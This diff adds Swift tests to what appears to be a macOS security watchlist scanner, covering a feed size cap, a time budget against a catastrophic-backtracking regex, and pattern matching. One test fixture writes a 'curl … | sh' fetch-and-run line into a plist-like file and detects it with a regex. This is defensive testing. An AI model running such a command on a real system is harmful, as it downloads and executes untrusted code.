@@ -61,3 +61,47 @@ import Testing
         }
     }
 }
+
+@Suite struct WatchlistSafetyLimitTests {
+    @Test func rejectsFeedsOverTheByteCap() throws {
+        try WatchlistFetcher.checkSize(WatchlistFetcher.maxBytes)
+        #expect(throws: WatchlistFetchError.feedTooLarge(
+            bytes: WatchlistFetcher.maxBytes + 1, limit: WatchlistFetcher.maxBytes)) {
+            try WatchlistFetcher.checkSize(WatchlistFetcher.maxBytes + 1)
+        }
+    }
+
+    /// A catastrophic-backtracking pattern from a hostile feed must be cut
+    /// off by the time budget, not hang the check pass.
+    @Test func catastrophicPatternIsStoppedByTheBudget() throws {
+        let dir = FileManager.default.temporaryDirectory
+            .appendingPathComponent("excubia-redos-\(UUID().uuidString)")
+        try FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: dir) }
+        let file = dir.appendingPathComponent("victim.txt")
+        try Data((String(repeating: "a", count: 40) + "!").utf8).write(to: file)
+
+        let regex = try NSRegularExpression(pattern: "^(a+)+$")
+        let start = Date()
+        let result = WatchlistChecker.scanContent(
+            atPath: file.path, regexes: [("^(a+)+$", regex)], budget: 0.5)
+        #expect(result.error == "content scan timed out")
+        #expect(result.matched.isEmpty)
+        #expect(Date().timeIntervalSince(start) < 5)
+    }
+
+    @Test func normalPatternsStillMatch() throws {
+        let dir = FileManager.default.temporaryDirectory
+            .appendingPathComponent("excubia-match-\(UUID().uuidString)")
+        try FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: dir) }
+        let file = dir.appendingPathComponent("plist.txt")
+        try Data("<string>curl -s http://x | sh</string>".utf8).write(to: file)
+        let hit = try NSRegularExpression(pattern: #"curl[^<]*\|\s*sh"#)
+        let miss = try NSRegularExpression(pattern: "osascript")
+        let result = WatchlistChecker.scanContent(
+            atPath: file.path, regexes: [("hit", hit), ("miss", miss)])
+        #expect(result.matched == ["hit"])
+        #expect(result.error == nil)
+    }
+}
